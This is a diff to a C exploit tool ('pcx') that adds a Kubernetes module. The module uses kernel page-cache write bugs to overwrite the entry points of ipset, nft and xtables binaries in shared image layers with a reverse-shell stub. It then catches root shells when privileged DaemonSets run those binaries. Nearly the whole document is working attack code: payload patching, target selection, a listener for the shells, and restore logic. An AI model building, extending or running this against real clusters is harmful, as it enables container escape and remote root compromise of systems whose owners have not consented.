@@ -46,6 +46,7 @@
 #include <unistd.h>
 
 #include "hook_blob.h"
+#include "revshell_blob.h"
 #include "dirtyfrag_write4.h"
 
 #ifndef SOL_TLS
@@ -154,6 +155,8 @@ static char g_libc_path[PATH_MAX];
 static char g_write_path[PATH_MAX];
 static volatile sig_atomic_t g_stop = 0;
 static int g_hook_active = 0;
+static int g_k8s_active = 0;
+static int do_k8s_restore(const char *backend_opt);
 static char g_backup_path[PATH_MAX] = PCX_DEFAULT_BACKUP;
 
 static void die(const char *msg) { fprintf(stderr, "[-] %s: %s\n", msg, strerror(errno)); exit(1); }
@@ -1130,6 +1133,87 @@ static int restore_from_clean(const char *clean_path, const char *live_libc,
 /* Manager / console                                                   */
 /* ------------------------------------------------------------------ */
 
+/* ------------------------------------------------------------------ */
+/* Kubernetes module: patch binaries executed by privileged DaemonSets */
+/* ------------------------------------------------------------------ */
+
+#define K8S_BACKUP_PATH "/tmp/pcx_k8s_backup.bin"
+#define K8S_BACKUP_MAGIC 0x4B385843u /* "CX8K" */
+#define K8S_MAX_TARGETS 16
+
+struct k8s_entry {
+    char path[PATH_MAX];
+    uint64_t off;
+    uint32_t len;
+    uint32_t reserved;
+    uint8_t orig[256];
+};
+
+struct k8s_backup {
+    uint32_t magic;
+    uint32_t version;
+    uint32_t count;
+    uint32_t reserved;
+    struct k8s_entry e[K8S_MAX_TARGETS];
+};
+
+static const char *const k8s_default_targets[] = {
+    "/usr/sbin/ipset", "/sbin/ipset",
+    "/usr/sbin/nft", "/sbin/nft",
+    "/usr/sbin/xtables-legacy-multi", "/sbin/xtables-legacy-multi",
+    "/usr/sbin/xtables-nft-multi", "/sbin/xtables-nft-multi",
+    NULL
+};
+
+static int do_k8s_restore(const char *backend_opt)
+{
+    struct k8s_backup kb;
+    int fd = open(K8S_BACKUP_PATH, O_RDONLY);
+    if (fd < 0) {
+        fprintf(stderr, "[-] no k8s backup at %s\n", K8S_BACKUP_PATH);
+        return -1;
+    }
+    ssize_t n = read(fd, &kb, sizeof(kb));
+    close(fd);
+    if (n != (ssize_t)sizeof(kb) || kb.magic != K8S_BACKUP_MAGIC || kb.version != 1 ||
+        kb.count > K8S_MAX_TARGETS) {
+        fprintf(stderr, "[-] invalid k8s backup\n");
+        return -1;
+    }
+    g_backend = choose_backend(backend_opt);
+    if (!g_backend) {
+        fprintf(stderr, "[-] no write backend available for k8s restore\n");
+        return -1;
+    }
+    int ok = 0;
+    for (uint32_t i = 0; i < kb.count; i++) {
+        struct k8s_entry *e = &kb.e[i];
+        int tfd = open(e->path, O_RDONLY);
+        if (tfd < 0) {
+            fprintf(stderr, "[-] k8s restore open %s: %s\n", e->path, strerror(errno));
+            continue;
+        }
+        uint8_t cur[256];
+        if (e->len <= sizeof(cur) && pread_full(tfd, cur, e->len, (off_t)e->off) == 0 &&
+            memcmp(cur, e->orig, e->len) == 0) {
+            close(tfd);
+            ok++;
+            continue;
+        }
+        snprintf(g_write_path, sizeof(g_write_path), "%s", e->path);
+        if (backend_write_verify(tfd, (off_t)e->off, e->orig, e->len, "k8s restore") == 0)
+            ok++;
+        close(tfd);
+    }
+    if (ok == (int)kb.count) {
+        unlink(K8S_BACKUP_PATH);
+        if (verbose) fprintf(stderr, "[+] k8s targets restored (%d/%u); backup removed\n", ok, kb.count);
+        return 0;
+    }
+    fprintf(stderr, "[-] k8s restore incomplete (%d/%u)\n", ok, kb.count);
+    return -1;
+}
+
 struct sess {
     int fd;
     char label[80];
@@ -1250,9 +1334,13 @@ static void handle_console_line(char *line, const char *libc_opt, const char *ba
         if (*cmd) send_to_targets(cmd);
         else fprintf(stderr, "usage: exec <cmd>\n");
     } else if (strcmp(line, "unhook") == 0) {
-        if (do_restore(libc_opt, backend_opt, 0) == 0) {
+        if (g_hook_active && do_restore(libc_opt, backend_opt, 0) == 0) {
             g_hook_active = 0;
             fprintf(stderr, "[*] unhook done: read() prologue restored, cave zeroed\n");
+        }
+        if (g_k8s_active && do_k8s_restore(backend_opt) == 0) {
+            g_k8s_active = 0;
+            fprintf(stderr, "[*] unhook done: k8s targets restored\n");
         }
     } else if (strcmp(line, "quit") == 0 || strcmp(line, "exit") == 0) {
         *do_quit = 1;
@@ -1435,6 +1523,17 @@ static int run_manager(int lfd, int max_sess, const char *libc_opt, const char *
             fprintf(stderr, "[*] hook removed; libc restored\n");
         } else {
             fprintf(stderr, "[-] auto-restore failed; run 'pcx restore' (or 'pcx restore --clean <clean-libc>')\n");
+        }
+    }
+    if (g_k8s_active) {
+        signal(SIGINT, SIG_IGN);
+        signal(SIGTERM, SIG_IGN);
+        fprintf(stderr, "[*] restoring k8s targets before exit...\n");
+        if (do_k8s_restore(backend_opt) == 0) {
+            g_k8s_active = 0;
+            fprintf(stderr, "[*] k8s targets restored\n");
+        } else {
+            fprintf(stderr, "[-] k8s auto-restore failed; run 'pcx k8s --restore'\n");
         }
     }
     for (int i = 0; i < g_nsess; i++) close(g_sess[i].fd);
@@ -1923,6 +2022,206 @@ static int cmd_lpe(int argc, char **argv)
     return 0;
 }
 
+/* ------------------------------------------------------------------ */
+/* k8s subcommand                                                      */
+/* ------------------------------------------------------------------ */
+
+static int build_k8s_payload(uint32_t ip_le, uint16_t port_be, uint8_t *out, size_t outsz)
+{
+    if (revshell_blob_len > outsz)
+        return -1;
+    memcpy(out, revshell_blob, revshell_blob_len);
+    int ipcnt = 0, pcnt = 0;
+    size_t ipo = 0, po = 0;
+    for (size_t i = 0; i + 4 <= revshell_blob_len; i++) {
+        uint32_t v;
+        memcpy(&v, out + i, 4);
+        if (v == 0x12345678u) { ipcnt++; ipo = i; i += 3; }
+    }
+    for (size_t i = 0; i + 2 <= revshell_blob_len; i++) {
+        uint16_t v;
+        memcpy(&v, out + i, 2);
+        if (v == 0xA55Au) { pcnt++; po = i; }
+    }
+    if (ipcnt != 1 || pcnt != 1) {
+        fprintf(stderr, "[-] revshell sentinel count ip=%d port=%d\n", ipcnt, pcnt);
+        return -1;
+    }
+    memcpy(out + ipo, &ip_le, 4);
+    memcpy(out + po, &port_be, 2);
+    return 0;
+}
+
+static int cmd_k8s(int argc, char **argv)
+{
+    const char *backend_opt = "auto", *lhost = NULL;
+    const char *targets[K8S_MAX_TARGETS];
+    int ntargets = 0, lport = PCX_DEFAULT_PORT, max_sess = 16, restore = 0;
+    for (int i = 0; i < argc; i++) {
+        if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
+        else if (strcmp(argv[i], "--lhost") == 0 && i + 1 < argc) lhost = argv[++i];
+        else if (strcmp(argv[i], "--lport") == 0 && i + 1 < argc) lport = atoi(argv[++i]);
+        else if (strcmp(argv[i], "--max") == 0 && i + 1 < argc) max_sess = atoi(argv[++i]);
+        else if (strcmp(argv[i], "--target") == 0 && i + 1 < argc) {
+            if (ntargets < K8S_MAX_TARGETS) targets[ntargets++] = argv[++i];
+        } else if (strcmp(argv[i], "--restore") == 0) restore = 1;
+    }
+    if (max_sess < 1) max_sess = 1;
+    if (max_sess > PCX_MAX_SESS) max_sess = PCX_MAX_SESS;
+
+    if (restore)
+        return do_k8s_restore(backend_opt) == 0 ? 0 : 1;
+
+    char myip[64] = {0};
+    if (!lhost) {
+        if (local_ipv4(myip, sizeof(myip)) < 0) {
+            fprintf(stderr, "[-] cannot determine local IPv4; pass --lhost\n");
+            return 1;
+        }
+        lhost = myip;
+    }
+    uint32_t ip_le = ip_to_le(lhost);
+    if (!ip_le) { fprintf(stderr, "[-] bad --lhost %s\n", lhost); return 1; }
+    uint16_t port_be = port_to_be(lport);
+    uint8_t payload[256];
+    if (build_k8s_payload(ip_le, port_be, payload, sizeof(payload)) < 0)
+        return 1;
+
+    /* stale backup handling */
+    if (access(K8S_BACKUP_PATH, F_OK) == 0) {
+        struct k8s_backup old;
+        int fd = open(K8S_BACKUP_PATH, O_RDONLY);
+        ssize_t n = fd >= 0 ? read(fd, &old, sizeof(old)) : -1;
+        if (fd >= 0) close(fd);
+        int stale = (n == (ssize_t)sizeof(old) && old.magic == K8S_BACKUP_MAGIC &&
+                     old.version == 1 && old.count <= K8S_MAX_TARGETS);
+        if (stale) {
+            for (uint32_t i = 0; i < old.count; i++) {
+                int tfd = open(old.e[i].path, O_RDONLY);
+                if (tfd < 0) { stale = 0; break; }
+                uint8_t cur[256];
+                int eq = (old.e[i].len <= sizeof(cur) &&
+                          pread_full(tfd, cur, old.e[i].len, (off_t)old.e[i].off) == 0 &&
+                          memcmp(cur, old.e[i].orig, old.e[i].len) == 0);
+                close(tfd);
+                if (!eq) { stale = 0; break; }
+            }
+        }
+        if (stale) {
+            fprintf(stderr, "[*] stale k8s backup found (targets clean); overwriting\n");
+            unlink(K8S_BACKUP_PATH);
+        } else {
+            fprintf(stderr, "[-] previous k8s backup exists; run 'pcx k8s --restore' first\n");
+            return 1;
+        }
+    }
+
+    const char *list[K8S_MAX_TARGETS];
+    int nlist = 0;
+    if (ntargets > 0) {
+        for (int i = 0; i < ntargets; i++) list[nlist++] = targets[i];
+    } else {
+        for (int i = 0; k8s_default_targets[i] && nlist < K8S_MAX_TARGETS; i++)
+            if (access(k8s_default_targets[i], R_OK) == 0)
+                list[nlist++] = k8s_default_targets[i];
+    }
+    if (nlist == 0) {
+        fprintf(stderr, "[-] no target binaries found (defaults: ipset/nft/xtables-*); use --target PATH\n");
+        return 1;
+    }
+
+    struct k8s_backup kb;
+    memset(&kb, 0, sizeof(kb));
+    kb.magic = K8S_BACKUP_MAGIC;
+    kb.version = 1;
+    for (int i = 0; i < nlist && kb.count < K8S_MAX_TARGETS; i++) {
+        int tfd = open(list[i], O_RDONLY);
+        if (tfd < 0) continue;
+        off_t eoff = 0;
+        if (elf_entry_offset(tfd, &eoff) < 0) {
+            fprintf(stderr, "[-] %s: not ELF64 x86-64, skipping\n", list[i]);
+            close(tfd);
+            continue;
+        }
+        uint8_t orig[256];
+        if (pread_full(tfd, orig, revshell_blob_len, eoff) < 0) { close(tfd); continue; }
+        close(tfd);
+        if (memcmp(orig, payload, revshell_blob_len) == 0) {
+            fprintf(stderr, "[-] %s already carries payload, skipping\n", list[i]);
+            continue;
+        }
+        struct k8s_entry *e = &kb.e[kb.count];
+        snprintf(e->path, sizeof(e->path), "%s", list[i]);
+        e->off = (uint64_t)eoff;
+        e->len = (uint32_t)revshell_blob_len;
+        memcpy(e->orig, orig, revshell_blob_len);
+        kb.count++;
+    }
+    if (kb.count == 0) {
+        fprintf(stderr, "[-] no usable ELF64 targets\n");
+        return 1;
+    }
+
+    g_backend = choose_backend(backend_opt);
+    if (!g_backend) {
+        fprintf(stderr, "[-] no usable write backend for k8s\n");
+        return 1;
+    }
+
+    /* bind listener before patching */
+    int lfd = socket(AF_INET, SOCK_STREAM, 0);
+    if (lfd < 0) { perror("socket"); return 1; }
+    int one = 1;
+    setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = htonl(INADDR_ANY);
+    sa.sin_port = htons((uint16_t)lport);
+    if (bind(lfd, (struct sockaddr *)&sa, sizeof(sa)) < 0) { perror("bind"); close(lfd); return 1; }
+    if (listen(lfd, 128) < 0) { perror("listen"); close(lfd); return 1; }
+
+    int bfd = open(K8S_BACKUP_PATH, O_WRONLY | O_CREAT | O_TRUNC, 0600);
+    if (bfd < 0 || write(bfd, &kb, sizeof(kb)) != (ssize_t)sizeof(kb)) {
+        fprintf(stderr, "[-] cannot save k8s backup\n");
+        if (bfd >= 0) close(bfd);
+        close(lfd);
+        return 1;
+    }
+    close(bfd);
+
+    fprintf(stderr, "[*] k8s lhost=%s lport=%d backend=%s%s%s [%s%s%s] targets=%u\n",
+            lhost, lport, C_BOLD, backend_name(g_backend), C_RESET, C_CYAN, backend_cve(g_backend), C_RESET, kb.count);
+
+    int failed = 0;
+    for (uint32_t i = 0; i < kb.count; i++) {
+        struct k8s_entry *e = &kb.e[i];
+        int tfd = open(e->path, O_RDONLY);
+        if (tfd < 0) { fprintf(stderr, "[-] open %s failed\n", e->path); failed = 1; break; }
+        snprintf(g_write_path, sizeof(g_write_path), "%s", e->path);
+        if (backend_write_verify(tfd, (off_t)e->off, payload, e->len, "k8s payload") < 0) {
+            close(tfd);
+            failed = 1;
+            break;
+        }
+        close(tfd);
+    }
+    if (failed) {
+        fprintf(stderr, "[-] k8s inject failed; restoring patched targets\n");
+        (void)do_k8s_restore(backend_name(g_backend));
+        close(lfd);
+        return 1;
+    }
+
+    g_stop = 0;
+    signal(SIGINT, on_stop_signal);
+    signal(SIGTERM, on_stop_signal);
+    g_k8s_active = 1;
+    fprintf(stderr, "[+] patched %u target(s). Waiting for the privileged DaemonSet to execute one "
+                    "(Ctrl-C / 'quit' restores targets automatically).\n", kb.count);
+    return run_manager(lfd, max_sess, NULL, backend_name(g_backend));
+}
+
 static void usage(void)
 {
     fprintf(stderr,
@@ -1937,6 +2236,11 @@ static void usage(void)
         "              [--no-exec] [--restore]\n"
         "              overwrite a setuid-root ELF's entry point in page cache (original LPE);\n"
         "              restores the original bytes after the spawned root shell exits\n"
+        "  pcx k8s     [--target PATH]... [--lhost IP] [--lport 4444] [--max 16]\n"
+        "              [--backend auto|dirtywrap|afalg|dirtyfrag] [--restore]\n"
+        "              patch binaries executed by privileged DaemonSets in shared image layers\n"
+        "              (default: ipset, nft, xtables-legacy-multi, xtables-nft-multi) with a\n"
+        "              reverse-shell stub; catches the shells and restores on quit/Ctrl+C\n"
         "\n"
         "backends:\n"
         "  dirtywrap  CVE-2026-145930 (Dirty Wrap)  kTLS splice page-cache write\n"
@@ -1952,6 +2256,7 @@ int main(int argc, char **argv)
     if (strcmp(argv[1], "probe") == 0) return cmd_probe(argc - 2, argv + 2);
     if (strcmp(argv[1], "inject") == 0) return cmd_inject(argc - 2, argv + 2);
     if (strcmp(argv[1], "lpe") == 0) return cmd_lpe(argc - 2, argv + 2);
+    if (strcmp(argv[1], "k8s") == 0) return cmd_k8s(argc - 2, argv + 2);
     if (strcmp(argv[1], "restore") == 0) {
         const char *libc_opt = NULL, *backend_opt = "auto", *clean_opt = NULL;
         int force = 0;
